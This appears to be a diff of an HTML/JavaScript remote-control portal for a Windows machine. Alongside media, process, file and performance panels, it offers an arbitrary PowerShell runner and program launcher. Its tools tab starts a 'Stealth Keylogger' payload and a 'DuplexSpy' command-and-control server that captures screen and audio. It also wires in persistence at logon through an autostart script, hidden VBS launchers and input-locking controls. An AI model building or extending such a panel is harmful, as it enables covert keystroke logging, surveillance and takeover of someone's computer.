+      <div id="remaplist" class="sub">No remaps yet.</div>
+    </div>
+  </div>
+</section>
+
+<!-- ================= MEDIA & COMMANDS ================= -->
+<section class="panel" id="tab-media">
+  <div class="grid g2">
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-upload"/></svg>Upload Media</div>
+      <div class="dz" id="dz">Drop video / audio / image files here<br><span style="font-size:11.5px">uploads land in the media folder</span></div>
+      <input type="file" id="dzfile" multiple hidden>
+      <div class="row" style="margin-top:12px">
+        <label class="sub row" style="gap:8px;cursor:pointer"><input type="checkbox" id="loop" checked>Loop playback</label>
+        <button class="btn xs" id="pickfiles">Choose files&hellip;</button>
+      </div>
+    </div>
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-play"/></svg>Active Playback</div>
+      <div id="playbar" class="sub">&mdash;</div>
+      <button class="btn danger xs" id="stopmedia" style="margin-top:10px"><svg class="ic"><use href="#i-stop"/></svg>Stop playback</button>
+    </div>
+    <div class="card" style="grid-column:1/-1">
+      <div class="sec-title"><svg class="ic"><use href="#i-folder"/></svg>Media Files</div>
+      <div id="medialist"></div>
+    </div>
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-term"/></svg>PowerShell Runner</div>
+      <textarea id="pscmd" spellcheck="false" placeholder="Get-Process | Select-Object -First 10"></textarea>
+      <button class="btn acc xs" id="runps" style="margin-top:10px"><svg class="ic"><use href="#i-play"/></svg>Run command</button>
+    </div>
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-app"/></svg>Program Launcher</div>
+      <input type="text" id="progname" placeholder="program path or name (notepad.exe)" style="margin-bottom:8px">
+      <input type="text" id="progargs" placeholder="arguments (optional)" style="margin-bottom:10px">
+      <button class="btn acc xs" id="runprog"><svg class="ic"><use href="#i-play"/></svg>Launch program</button>
+    </div>
+  </div>
+</section>
+
+<!-- ================= PROCESSES & MONITOR ================= -->
+<section class="panel" id="tab-proc">
+  <div class="card" style="margin-bottom:16px">
+    <div class="sec-title"><svg class="ic"><use href="#i-gauge"/></svg>Sources</div>
+    <div class="row">
+      <span class="b" id="src-rtss">RTSS: --</span><span class="b" id="src-ab">AB: --</span><span class="b" id="src-nv">GPU: --</span>
+      <button class="btn xs" id="launch-rtss">Launch RTSS</button>
+      <button class="btn xs" id="launch-ab">Launch Afterburner</button>
+      <button class="btn xs" id="osdbtn">PC Screen OSD</button>
+    </div>
+  </div>
+  <div class="perfgrid" style="margin-bottom:16px">
+    <div class="pcard"><div class="ph"><b>FPS</b><span class="big" id="m-fps">--</span></div><canvas id="c-fps"></canvas><div class="pmeta" id="m-fps-meta"></div><div class="row" style="justify-content:space-between"><span class="sub mono" id="m-ft"></span><span class="sub mono" id="m-fps-api"></span></div></div>
+    <div class="pcard"><div class="ph"><b>GPU</b><span class="big" id="m-gpu-util">--</span></div><canvas id="c-gpu"></canvas><div class="pmeta" id="m-gpu-meta"></div><div class="row" style="justify-content:space-between"><span class="sub mono" id="m-gpu-name"></span><span class="sub mono" id="m-gpu-temp"></span></div></div>
+    <div class="pcard"><div class="ph"><b>CPU</b><span class="big" id="m-cpu-util">--</span></div><canvas id="c-cpu"></canvas><div class="pmeta" id="m-cpu-meta"></div><div class="row" style="justify-content:space-between"><span class="sub mono" id="m-cpu-name"></span><span class="sub mono" id="m-cpu-temp"></span></div></div>
+    <div class="pcard"><div class="ph"><b>RAM</b><span class="big" id="m-ram-util">--</span></div><canvas id="c-ram"></canvas><div class="pmeta" id="m-ram-meta"></div><div class="row" style="justify-content:space-between"><span class="sub mono" id="m-ram-used"></span><span class="sub mono" id="m-ram-total"></span></div></div>
+  </div>
+  <div class="card">
+    <div class="sec-title"><svg class="ic"><use href="#i-app"/></svg>Processes</div>
+    <div class="fbar" style="margin-bottom:12px">
+      <input type="search" id="psearch" placeholder="Search processes&hellip;" style="flex:1;min-width:180px">
+      <label class="sub row" style="gap:7px;cursor:pointer"><input type="checkbox" id="pgui">GUI only</label>
+      <button class="btn xs" id="prefresh"><svg class="ic"><use href="#i-gauge"/></svg>Refresh</button>
+    </div>
+    <div class="tblwrap"><table class="tbl"><thead><tr><th>PID</th><th>Name</th><th style="width:90px">CPU</th><th style="width:110px">Memory</th><th>Title</th><th></th></tr></thead><tbody id="proctbody"></tbody></table></div>
+  </div>
+</section>
+
+<!-- ================= FILES ================= -->
+<section class="panel" id="tab-files">
+  <div class="card" style="margin-bottom:16px">
+    <div class="fbar">
+      <select id="fsroot" title="drive / place"></select>
+      <input type="text" id="fspath" placeholder="C:\path\to\folder" spellcheck="false" style="flex:1;min-width:200px">
+      <button class="btn xs acc" id="fsgo"><svg class="ic"><use href="#i-open"/></svg>Go</button>
+      <input type="search" id="fsq" placeholder="Search this folder&hellip;" style="flex:1;min-width:160px">
+      <button class="btn xs" id="fsgo2"><svg class="ic"><use href="#i-search"/></svg>Search</button>
+    </div>
+    <div class="row" id="fsbmarks" style="margin-top:12px"></div>
+    <hr style="border:0;border-top:1px solid var(--line);margin:14px 0">
+    <div class="fbar">
+      <button class="btn xs" id="fsmkdir"><svg class="ic"><use href="#i-plus"/></svg>New folder</button>
+      <button class="btn xs" id="fsnewfile"><svg class="ic"><use href="#i-file"/></svg>New file</button>
+      <button class="btn xs" id="fsuppick"><svg class="ic"><use href="#i-upload"/></svg>Upload here</button>
+      <input type="file" id="fsupinput" multiple hidden>
+      <span class="hspace"></span>
+      <span id="fsclipbar" class="sub" style="display:none"></span>
+    </div>
+  </div>
+  <div class="card">
+    <div id="fslist"><p class="sub">Loading&hellip;</p></div>
+    <div id="fssearchres"></div>
+  </div>
+</section>
+
+<!-- ================= TOOLS ================= -->
+<section class="panel" id="tab-tools">
+  <div class="grid g2">
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-key"/></svg>Stealth Keylogger</div>
+      <p class="sub" style="margin:-6px 0 14px">Payload build (<span class="mono">stealthkeylogger\payload\keylogger.exe</span>) logs to a temp sink unless started with <span class="mono">-tag &lt;path&gt;</span>. Stop kills both release and debug builds.</p>
+      <div class="row">
+        <button class="btn acc" id="kl-start"><svg class="ic"><use href="#i-play"/></svg>Start keylogger</button>
+        <button class="btn danger" id="kl-stop"><svg class="ic"><use href="#i-stop"/></svg>Stop keylogger</button>
+      </div>
+    </div>
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-monitor"/></svg>DuplexSpy C2</div>
+      <p class="sub" style="margin:-6px 0 14px">Command &amp; control server for the duplexspy client (<span class="mono">duplexspy\c2\DuplexSpyCS.exe</span>). Screen / audio capture station.</p>
+      <div class="row">
+        <button class="btn acc" id="ds-start"><svg class="ic"><use href="#i-play"/></svg>Start C2 server</button>
+        <button class="btn danger" id="ds-stop"><svg class="ic"><use href="#i-stop"/></svg>Stop C2 server</button>
+        <button class="btn xs" id="ds-folder"><svg class="ic"><use href="#i-folder"/></svg>Open folder</button>
+      </div>
+    </div>
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-term"/></svg>Portal Maintenance</div>
+      <p class="sub" style="margin:-6px 0 14px">Edit the portal live from disk &mdash; save <span class="mono">portal.html</span> and refresh the browser. Fallback UI is compiled into Portal.exe if the file goes missing.</p>
+      <div class="row">
+        <button class="btn xs" id="pm-edit"><svg class="ic"><use href="#i-edit"/></svg>Open C:\ADMIN in Explorer</button>
+        <button class="btn xs" id="pm-token"><svg class="ic"><use href="#i-file"/></svg>Show portal token</button>
+        <button class="btn xs" id="pm-logs"><svg class="ic"><use href="#i-folder"/></svg>Open logs folder</button>
+      </div>
+    </div>
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-power"/></svg>Autostart &amp; Launchers</div>
+      <p class="sub" style="margin:-6px 0 14px"><span class="mono">PORTAL-AUTOSTART.bat</span> re-launches the portal at logon via <span class="mono">lib\autostart.ps1</span>. Hidden VBS launchers start PORTAL / DUPLEX without a console window. Escape hatches: <b>Ctrl+Alt+Del</b> and <b>Ctrl+Alt+F12</b>.</p>
+      <div class="row">
+        <button class="btn xs" id="as-run"><svg class="ic"><use href="#i-play"/></svg>Run PORTAL-AUTOSTART.bat</button>
+        <span class="sub" id="as-out"></span>
+      </div>
+    </div>
+  </div>
+</section>
+</main>
+
+<!-- modal + toasts -->
+<div class="modal" id="modal">
+  <div class="mbox">
+    <div class="mhead"><b id="modaltitle">preview</b><button class="btn xs" id="msave" style="display:none"><svg class="ic"><use href="#i-edit"/></svg>Save</button><button class="btn xs" id="mclose"><svg class="ic"><use href="#i-x"/></svg></button></div>
+    <div class="mbody" id="modalbody"></div>
+  </div>
+</div>
+<div class="toasts" id="toasts"></div>
+
+<script>
+"use strict";
+/* ================= helpers ================= */
+var $id = function(id){ return document.getElementById(id); };
+function esc(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;'); }
+function ic(name, cls){ return '<svg class="ic '+(cls||'')+'" width="15" height="15"><use href="#i-'+name+'"/></svg>'; }
+function toast(msg, kind){
+  var t = document.createElement('div');
+  t.className = 'toast ' + (kind || '');
+  t.textContent = msg;
+  $id('toasts').appendChild(t);
+  setTimeout(function(){ t.style.opacity='0'; t.style.transition='.3s'; setTimeout(function(){ t.remove(); },320); }, 3200);
+}
+function jget(url){ return fetch(url).then(function(r){ return r.json(); }); }
+function post(url, body){ return fetch(url,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(body)}).then(function(r){ return r.json(); }); }
+
+/* ================= tabs ================= */
+var tabbtns = document.querySelectorAll('.tabbtn');
+function showTab(name){
+  for (var i=0;i<tabbtns.length;i++) tabbtns[i].classList.toggle('on', tabbtns[i].getAttribute('data-tab')===name);
+  var panels = ['dash','kb','media','proc','files','tools'];
+  for (var j=0;j<panels.length;j++){ var p=$id('tab-'+panels[j]); if(p) p.classList.toggle('on', panels[j]===name); }
+  try{ localStorage.setItem('ps-tab', name); }catch(e){}
+}
+for (var ti=0; ti<tabbtns.length; ti++) (function(b){ b.onclick=function(){ showTab(b.getAttribute('data-tab')); }; })(tabbtns[ti]);
+
+/* ================= state / input locks ================= */
+var state = { keys:[], mouse:{}, allKeyboard:false, allMouse:false };
+function paint(){
+  var held = {};
+  for (var i=0;i<(state.keys||[]).length;i++) held[String(state.keys[i]).toUpperCase()] = true;
+  var btns = document.querySelectorAll('#kbgrid .key');
+  for (i=0;i<btns.length;i++){
+    var k = btns[i].getAttribute('data-k'); if(!k) continue;
+    btns[i].classList.toggle('on', !!held[k.toUpperCase()]);
+  }
+  var eb = document.querySelectorAll('#extrakg .key');
+  for (i=0;i<eb.length;i++){
+    k = eb[i].getAttribute('data-k'); if(!k) continue;
+    eb[i].classList.toggle('on', !!held[k.toUpperCase()]);
+  }
+  var mb = document.querySelectorAll('#mousegrid .mbtn');
+  for (i=0;i<mb.length;i++){
+    var mk = mb[i].getAttribute('data-m'); if(!mk) continue;
+    mb[i].classList.toggle('on', !!(state.mouse && state.mouse[mk]));
+  }
+  $id('tile-allkb').classList.toggle('on', !!state.allKeyboard);
+  $id('tile-allms').classList.toggle('on', !!state.allMouse);
+}
+function refresh(){ return jget('/api/state').then(function(s){ state = s; paint(); }); }
+
+/* ================= keyboard grid ================= */
+var KB_ROWS = [
+  [['ESC','Esc'],'GAP',['F1','F1'],['F2','F2'],['F3','F3'],['F4','F4'],'GAP',['F5','F5'],['F6','F6'],['F7','F7'],['F8','F8'],'GAP',['F9','F9'],['F10','F10'],['F11','F11'],['F12','F12'],'GAP',['PRINTSCREEN','PrtSc'],['SCROLLLOCK','ScrLk'],['PAUSE','Pause']],
+  [['BACKTICK','`'],['1','1'],['2','2'],['3','3'],['4','4'],['5','5'],['6','6'],['7','7'],['8','8'],['9','9'],['0','0'],['MINUS','-'],['EQUALS','='],['BACKSPACE','Backspace','w-20'],'GAP',['INSERT','Ins'],['HOME','Home'],['PGUP','PgUp'],'GAP',['NUMLOCK','Num'],['NUMDIV','/'],['NUMMUL','*'],['NUMSUB','-']],
+  [['TAB','Tab','w-15'],['Q','Q'],['W','W'],['E','E'],['R','R'],['T','T'],['Y','Y'],['U','U'],['I','I'],['O','O'],['P','P'],['LBRACKET','['],['RBRACKET',']'],['BACKSLASH','\\','w-15'],'GAP',['DELETE','Del'],['END','End'],['PGDN','PgDn'],'GAP',['NUM7','7'],['NUM8','8'],['NUM9','9'],['NUMADD','+']],
+  [['CAPS','Caps','w-20'],['A','A'],['S','S'],['D','D'],['F','F'],['G','G'],['H','H'],['J','J'],['K','K'],['L','L'],['SEMICOLON',';'],['APOSTROPHE',"'"],['ENTER','Enter','w-20'],'GAP',['NUM4','4'],['NUM5','5'],['NUM6','6']],
+  [['SHIFT','Shift','w-25'],['Z','Z'],['X','X'],['C','C'],['V','V'],['B','B'],['N','N'],['M','M'],['COMMA',','],['PERIOD','.'],['SLASH','/'],['SHIFT','Shift','w-25'],'GAP',['UP','\u2191'],'GAP',['NUM1','1'],['NUM2','2'],['NUM3','3']],
+  [['CTRL','Ctrl','w-15'],['WIN','Win','w-15'],['ALT','Alt','w-15'],['SPACE','Space','w-space'],['ALT','Alt','w-15'],['APPS','Menu','w-15'],['CTRL','Ctrl','w-15'],'GAP',['LEFT','\u2190'],['DOWN','\u2193'],['RIGHT','\u2192'],'GAP',['NUM0','0','w-20'],['NUMDOT','.']]
+];
+var EXTRA_KEYS = [['MEDIAPREV','Media Prev'],['MEDIAPLAY','Play/Pause'],['MEDIASTOP','Media Stop'],['MEDIANEXT','Media Next'],['MEDIAMUTE','Mute'],['MEDIAVOLDN','Vol -'],['MEDIAVOLUP','Vol +'],['BROWSERBACK','Browser Back'],['BROWSERFWD','Browser Fwd'],['BROWSERREFRESH','Reload'],['BROWSERHOME','Home']];
+var MOUSE = [['left','Left Click'],['right','Right Click'],['middle','Middle Click'],['wheel','Scroll Wheel'],['move','Cursor Move']];
+
+function keyBtn(k, label, cls){
+  var b = document.createElement('button');
+  b.className = 'key' + (cls ? ' '+cls : '');
+  b.textContent = label || k;
+  b.setAttribute('data-k', k);
+  b.onclick = function(){ fetch('/api/toggle?k='+encodeURIComponent(k)).then(function(){ refresh(); }); };
+  return b;
+}
+function buildKb(){
+  var g = $id('kbgrid'); g.innerHTML='';
+  for (var r=0;r<KB_ROWS.length;r++){
+    var row = document.createElement('div'); row.className='kbrow';
+    for (var c=0;c<KB_ROWS[r].length;c++){
+      var cell = KB_ROWS[r][c];
+      if (cell === 'GAP'){ var sp=document.createElement('span'); sp.className='gap'; row.appendChild(sp); continue; }
+      row.appendChild(keyBtn(cell[0], cell[1], cell[2]));
+    }
+    g.appendChild(row);
+  }
+  var ek = $id('extrakg'); ek.innerHTML='';
+  for (var e=0;e<EXTRA_KEYS.length;e++) ek.appendChild(keyBtn(EXTRA_KEYS[e][0], EXTRA_KEYS[e][1], 'w-25'));
+  var mg = $id('mousegrid'); mg.innerHTML='';
+  for (m=0;m<MOUSE.length;m++){
+    (function(pair){
+      var b=document.createElement('button'); b.className='mbtn'; b.setAttribute('data-m',pair[0]);
+      b.innerHTML = ic('mouse') + '<span>'+esc(pair[1])+'</span>';
+      b.onclick=function(){ fetch('/api/mouse?k='+encodeURIComponent(pair[0])).then(function(){ refresh(); }); };
+      mg.appendChild(b);
+    })(MOUSE[m]);
+  }
+}
+
+/* all-input tiles */
+$id('tile-allkb').onclick = function(){ fetch('/api/input?k=keyboard').then(function(){ refresh(); }); };
+$id('tile-allms').onclick = function(){ fetch('/api/input?k=mouse').then(function(){ refresh(); }); };
+
+/* release / quit */
+function releaseAll(){ fetch('/api/releaseall').then(function(){ toast('All inputs released','ok'); refresh(); }); }
+$id('release').onclick = releaseAll;
+$id('release-top').onclick = releaseAll;
+$id('quit').onclick = function(){
+  if (!confirm('Quit the portal server?')) return;
+  fetch('/api/quit').catch(function(){}); toast('Portal quitting\u2026','bad');
+};
+
+/* ================= audio & display ================= */
+var sys = {};
+function renderSys(){
+  var v = (sys.volume != null) ? Math.round(sys.volume*100) : null;
+  if (v != null){ $id('vol').value = v; }
+  $id('volnum').textContent = (v!=null? v+'%':'--');
+  $id('mutestate').textContent = sys.muted ? 'MUTED' : 'on';
+  $id('mutestate').className = 'b ' + (sys.muted ? 'bad' : 'ok');
+  var st = $id('screenstate');
+  st.textContent = sys.screenOff ? 'OFF' : 'ON';
+  st.className = 'badge b ' + (sys.screenOff ? 'warn' : 'ok');
+  $id('screenoff').disabled = !!sys.screenOff;
+  $id('screenon').disabled = !sys.screenOff;
+}
+function refreshSys(){ return jget('/api/sys').then(function(s){ sys=s; renderSys(); }).catch(function(){}); }
+$id('vol').oninput = function(){ $id('volnum').textContent = this.value+'%'; };
+$id('vol').onchange = function(){ fetch('/api/volume?level='+(this.value/100)).then(refreshSys); };
+$id('volup').onclick   = function(){ fetch('/api/volume?step=up').then(refreshSys); };
+$id('voldown').onclick = function(){ fetch('/api/volume?step=down').then(refreshSys); };
+$id('mute').onclick    = function(){ fetch('/api/volume?mute=1').then(function(){ toast('Mute toggled'); refreshSys(); }); };
+$id('screenoff').onclick = function(){ fetch('/api/screen?state=off').then(function(){ toast('Monitor off'); refreshSys(); }); };
+$id('screenon').onclick  = function(){ fetch('/api/screen?state=on').then(function(){ toast('Monitor on'); refreshSys(); }); };
+
+/* desktop & power actions */
+function sysAct(a, msg){
+  if (msg && !confirm(msg)) return;
+  jget('/api/action?do='+encodeURIComponent(a)).then(function(j){ toast(j.ok ? ('Action: '+a) : (j.error||'Failed'), j.ok?'ok':'bad'); }).catch(function(){ toast('Action failed','bad'); });
+}
+$id('act-desktop').onclick  = function(){ sysAct('desktop'); };
+$id('act-taskbar').onclick  = function(){ sysAct('taskbar'); };
+$id('act-lock').onclick     = function(){ sysAct('lock'); };
+$id('act-logout').onclick   = function(){ sysAct('logout','Sign out of the session?'); };
+$id('act-sleep').onclick    = function(){ sysAct('sleep','Suspend the machine?'); };
+$id('act-restart').onclick  = function(){ sysAct('restart','Restart the machine?'); };
+$id('act-shutdown').onclick = function(){ sysAct('shutdown','Shut down the machine?'); };
+
+/* ================= media ================= */
+var media = { playing:false, kind:'', loop:false, files:[] };
+function renderMedia(){
+  var pb = $id('playbar'), dp = $id('dash-play');
+  if (media.playing){
+    var txt = '<b>'+esc(media.name||'?')+'</b> &middot; '+esc(media.kind||'') + (media.loop?' &middot; loop':'');
+    pb.innerHTML = txt; dp.innerHTML = txt;
+  } else {
+    pb.textContent = 'Nothing playing.';
+    dp.innerHTML = '<span class="mut">No media currently playing.</span>';
+  }
+  var list = $id('medialist'); list.innerHTML='';
+  if (!media.files || !media.files.length){ list.innerHTML='<p class="sub">Media folder is empty &mdash; drop files above to upload.</p>'; return; }
+  for (var i=0;i<media.files.length;i++){
+    (function(f){
+      var row=document.createElement('div'); row.className='frow';
+      var kind = f.kind||'file';
+      var iconName = kind==='video'?'play':kind==='audio'?'vol':'image';
+      if(!['play','vol'].includes(iconName) && !document.getElementById('i-'+iconName)) iconName='file';
+      row.innerHTML = '<span class="fic">'+ic(kind==='video'?'play':kind==='audio'?'vol':kind==='image'?'monitor':'file')+'</span>'
+        +'<span class="fn"><b>'+esc(f.name)+'</b><small>'+fmtSize(f.size)+' &middot; '+esc(kind)+'</small></span>';
+      var acts=document.createElement('span'); acts.className='fa';
+      var bp=document.createElement('button'); bp.className='btn xs acc'; bp.innerHTML=ic('play')+'Play';
+      bp.onclick=function(){ fetch('/api/play?name='+encodeURIComponent(f.name)+'&loop='+($id('loop').checked?'1':'0')).then(function(){ toast('Playing '+f.name,'ok'); refreshMedia(); }); };
+      var bd=document.createElement('button'); bd.className='btn xs'; bd.innerHTML=ic('dl')+'DL';
+      bd.onclick=function(){ location.href='/api/fs/download?path='+encodeURIComponent(mediaDir()+'/'+f.name); };
+      var bx=document.createElement('button'); bx.className='btn xs danger'; bx.innerHTML=ic('trash');
+      bx.onclick=function(){ if(confirm('Delete '+f.name+' ?')) fetch('/api/delete?name='+encodeURIComponent(f.name)).then(function(){ toast('Deleted '+f.name); refreshMedia(); }); };
+      acts.appendChild(bp); acts.appendChild(bd); acts.appendChild(bx);
+      row.appendChild(acts); list.appendChild(row);
+    })(media.files[i]);
+  }
+}
+function fmtSize(n){ if(n==null) return ''; n=Number(n); if(n<1024) return n+' B'; if(n<1048576) return (n/1024).toFixed(1)+' KB'; if(n<1073741824) return (n/1048576).toFixed(1)+' MB'; return (n/1073741824).toFixed(2)+' GB'; }
+function mediaDir(){ try{ var m=media.dir; if(m) return m; }catch(e){} return 'C:\\ADMIN\\uploads'; }
+function refreshMedia(){ return jget('/api/media').then(function(m){ media=m; renderMedia(); }).catch(function(){}); }
+$id('stopmedia').onclick = function(){ fetch('/api/stopmedia').then(function(){ toast('Playback stopped'); refreshMedia(); }); };
+
+/* upload via dropzone */
+var dz=$id('dz'), dzf=$id('dzfile');
+dz.onclick=function(){ dzf.click(); };
+$id('pickfiles').onclick=function(e){ e.stopPropagation(); dzf.click(); };
+dz.ondragover=function(e){ e.preventDefault(); dz.classList.add('over'); };
+dz.ondragleave=function(){ dz.classList.remove('over'); };
+dz.ondrop=function(e){ e.preventDefault(); dz.classList.remove('over'); uploadDz(e.dataTransfer.files); };
+dzf.onchange=function(){ uploadDz(this.files); this.value=''; };
+function uploadDz(files){
+  if(!files||!files.length) return;
+  for (var i=0;i<files.length;i++){
+    (function(file){
+      var xhr=new XMLHttpRequest();
+      xhr.open('POST','/api/upload?name='+encodeURIComponent(file.name));
+      xhr.onload=function(){ toast((xhr.status<300?'Uploaded ':'Upload failed: ')+file.name, xhr.status<300?'ok':'bad'); };
+      xhr.send(file);
+    })(files[i]);
+  }
+  setTimeout(refreshMedia, 600);
+}
+
+/* ================= remaps ================= */
+function applyRemap(url){ return jget(url).then(function(d){ renderRemaps(d); toast('Remap updated','ok'); }).catch(function(){ toast('Remap failed','bad'); }); }
+function refreshRemaps(){ return jget('/api/remaps').then(renderRemaps).catch(function(){}); }
+function renderRemaps(d){
+  var box=$id('remaplist'); if(!box) return;
+  var out=[];
+  var ks=(d&&d.keys)||[], ms=(d&&d.mouse)||[];
+  for(var i=0;i<ks.length;i++) out.push('<span class="b">'+esc(ks[i].from)+' &rarr; '+esc(ks[i].to)+'</span>');
+  for(i=0;i<ms.length;i++) out.push('<span class="b warn">'+esc(ms[i].from)+' &rarr; '+esc(ms[i].to)+'</span>');
+  box.innerHTML = out.length ? ('<div class="row">'+out.join('')+'</div>') : 'No remaps yet.';
+}
+$id('rkadd').onclick   = function(){ applyRemap('/api/remap?type=key&from='+encodeURIComponent($id('rkfrom').value)+'&to='+encodeURIComponent($id('rkto').value)); };
+$id('rmadd').onclick   = function(){ applyRemap('/api/remap?type=mouse&from='+encodeURIComponent($id('rmfrom').value)+'&to='+encodeURIComponent($id('rmto').value)); };
+$id('rkclear').onclick = function(){ if(confirm('Clear all key + mouse remaps?')) applyRemap('/api/remapclear'); };
+
+/* ================= run ps / prog ================= */
+function runPs(cmd){ return post('/api/run',{mode:'ps',cmd:cmd}).then(function(j){ toast(j.ok!==false?'Command finished':'PS error','ok'); }).catch(function(){ toast('Run failed','bad'); }); }
+$id('runps').onclick = function(){ var c=$id('pscmd').value.trim(); if(!c) return; runPs(c); };
+$id('runprog').onclick = function(){ post('/api/run',{mode:'prog',prog:$id('progname').value,args:$id('progargs').value}).then(function(j){ toast(j.ok!==false?'Program launched':'Launch failed','ok'); }).catch(function(){ toast('Launch failed','bad'); }); };
+
+/* ================= tools tab ================= */
+$id('kl-start').onclick = function(){ post('/api/run',{mode:'prog',prog:'C:\\ADMIN\\KEYLOG.bat'}).then(function(){ toast('Keylogger started','ok'); }).catch(function(){ toast('Start failed','bad'); }); };
+$id('kl-stop').onclick  = function(){ runPs("Stop-Process -Name keylogger,keylogger_debug -ErrorAction SilentlyContinue; 'keylogger stopped'").then(function(){}); toast('Keylogger stop signal sent','ok'); };
+$id('ds-start').onclick = function(){ post('/api/run',{mode:'prog',prog:'C:\\ADMIN\\duplexspy\\c2\\DuplexSpyCS.exe'}).then(function(){ toast('DuplexSpy C2 started','ok'); }).catch(function(){ toast('Start failed','bad'); }); };
+$id('ds-stop').onclick  = function(){ runPs("Stop-Process -Name DuplexSpyCS -ErrorAction SilentlyContinue; 'duplexspy stopped'").then(function(){}); toast('DuplexSpy C2 stop signal sent','ok'); };
+$id('ds-folder').onclick= function(){ fetch('/api/fs/open?path='+encodeURIComponent('C:\\ADMIN\\duplexspy')).catch(function(){}); toast('Opened duplexspy folder'); };
+$id('pm-edit').onclick  = function(){ fetch('/api/fs/open?path='+encodeURIComponent('C:\\ADMIN')); };
+$id('pm-logs').onclick  = function(){ fetch('/api/fs/open?path='+encodeURIComponent('C:\\ADMIN\\logs')); };
+$id('as-run').onclick   = function(){ post('/api/run',{mode:'prog',prog:'C:\\ADMIN\\PORTAL-AUTOSTART.bat'}).then(function(j){ $id('as-out').textContent=j.ok?'autostart script executed':'see output'; toast('Autostart ran','ok'); }).catch(function(){ toast('Run failed','bad'); }); };
+
+/* ================= processes ================= */
+var procs = [];
+function renderProcs(){
+  var q = ($id('psearch').value||'').toLowerCase(), guiOnly = $id('pgui').checked;
+  var tb=$id('proctbody'); tb.innerHTML=''; var n=0;
+  for (var i=0;i<procs.length;i++){
+    var p=procs[i];
+    if (guiOnly && !p.gui) continue;
+    if (q && String(p.name||'').toLowerCase().indexOf(q)<0 && String(p.title||'').toLowerCase().indexOf(q)<0) continue;
+    n++;
+    var tr=document.createElement('tr');
+    tr.innerHTML='<td class="num">'+esc(p.pid)+'</td><td>'+esc(p.name||'?')+'</td>'
+      +'<td class="num">'+(p.cpu!=null?Math.round(p.cpu)+'%':'--')+'</td>'
+      +'<td class="num">'+fmtSize(p.mem!=null?p.mem:(p.working!=null?p.working:0))+'</td>'
+      +'<td style="max-width:340px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap" title="'+esc(p.title||'')+'">'+esc(p.title||'')+'</td>';
+    var td=document.createElement('td');
+    var wrap=document.createElement('span'); wrap.className='acts';
+    var bk=document.createElement('button'); bk.className='btn xs danger'; bk.innerHTML=ic('trash')+'<span>Kill</span>';
+    (function(pid){ bk.onclick=function(){ fetch('/api/kill?pid='+pid+'&tree=0').then(function(r){return r.json();}).then(function(j){ toast(j.ok?'Killed PID '+pid:(j.error||'failed'), j.ok?'ok':'bad'); refreshProcs(); }); }; })(p.pid);
+    var bt=document.createElement('button'); bt.className='btn xs'; bt.innerHTML=ic('tools')+'<span>Tree</span>';
+    (function(pid){ bt.onclick=function(){ if(confirm('Kill PID '+pid+' with process tree?')) fetch('/api/kill?pid='+pid+'&tree=1').then(function(r){return r.json();}).then(function(j){ toast(j.ok?'Tree killed':(j.error||'failed'), j.ok?'ok':'bad'); refreshProcs(); }); }; })(p.pid);
+    wrap.appendChild(bk); wrap.appendChild(bt); td.appendChild(wrap); tr.appendChild(td); tb.appendChild(tr);
+  }
+  if(!n) tb.innerHTML='<tr><td colspan="6" class="sub">No matching processes.</td></tr>';
+}
+function refreshProcs(){ return jget('/api/procs').then(function(l){ procs=l; renderProcs(); }).catch(function(){}); }
+$id('psearch').oninput=function(){ renderProcs(); };
+$id('pgui').onchange=function(){ renderProcs(); };
+$id('prefresh').onclick=function(){ refreshProcs(); toast('Process list refreshed'); };
+
+/* ================= perf charts ================= */
+var perfHist={fps:[],gpu:[],cpu:[],ram:[]};
+function pushHist(arr,v){ if(v==null||isNaN(v)) return; arr.push(Number(v)); while(arr.length>60) arr.shift(); }
+function drawChart(id,hist,maxV,color){
+  var cv=$id(id); if(!cv||!cv.offsetWidth) return;
+  var dpr=window.devicePixelRatio||1, w=cv.offsetWidth, h=74;
+  if(cv.width!==Math.round(w*dpr)){ cv.width=Math.round(w*dpr); cv.height=Math.round(h*dpr); }
+  var ctx=cv.getContext('2d'); ctx.setTransform(dpr,0,0,dpr,0,0); ctx.clearRect(0,0,w,h);
+  ctx.strokeStyle='rgba(148,163,184,.12)'; ctx.lineWidth=1;
+  for(var g=1;g<4;g++){ var yy=h*g/4+.5; ctx.beginPath(); ctx.moveTo(0,yy); ctx.lineTo(w,yy); ctx.stroke(); }
+  if(!hist.length){ return; }
+  var max=maxV!=null?maxV:(Math.max.apply(null,hist)*1.15||1);
+  function X(i){ return hist.length<2 ? w : i/(hist.length-1)*w; }
+  function Y(v){ return h-Math.min(1,v/max)*(h-6)-3; }
+  ctx.beginPath(); ctx.moveTo(X(0),Y(hist[0]));
+  for(var i=1;i<hist.length;i++) ctx.lineTo(X(i),Y(hist[i]));
+  var grd=ctx.createLinearGradient(0,0,0,h); grd.addColorStop(0,color+'4d'); grd.addColorStop(1,color+'05');
+  ctx.lineTo(w,h); ctx.lineTo(0,h); ctx.closePath(); ctx.fillStyle=grd; ctx.fill();
+  ctx.beginPath(); ctx.moveTo(X(0),Y(hist[0]));
+  for(i=1;i<hist.length;i++) ctx.lineTo(X(i),Y(hist[i]));
+  ctx.strokeStyle=color; ctx.lineWidth=1.8; ctx.lineJoin='round'; ctx.stroke();
+}
+function renderPerf(d){
+  if(!d||!d.ready) return;
+  var ob=$id('osdbtn');
+  ob.classList.toggle('on', !!d.osd);
+  ob.innerHTML = ic('monitor') + (d.osd?'<span>PC Screen OSD: ON</span>':'<span>PC Screen OSD</span>');
+  var src=d.sources||{};
+  $id('src-rtss').textContent='RTSS: '+(src.rtss?'live':'off'); $id('src-rtss').className='b '+(src.rtss?'ok':'');
+  $id('src-ab').textContent='AB: '+(src.afterburner?'live':'off'); $id('src-ab').className='b '+(src.afterburner?'ok':'');
+  $id('src-nv').textContent='GPU: '+(src.nvidia?'nvidia-smi':(src.afterburner?'Afterburner':'basic')); $id('src-nv').className='b '+((src.nvidia||src.afterburner)?'ok':'warn');
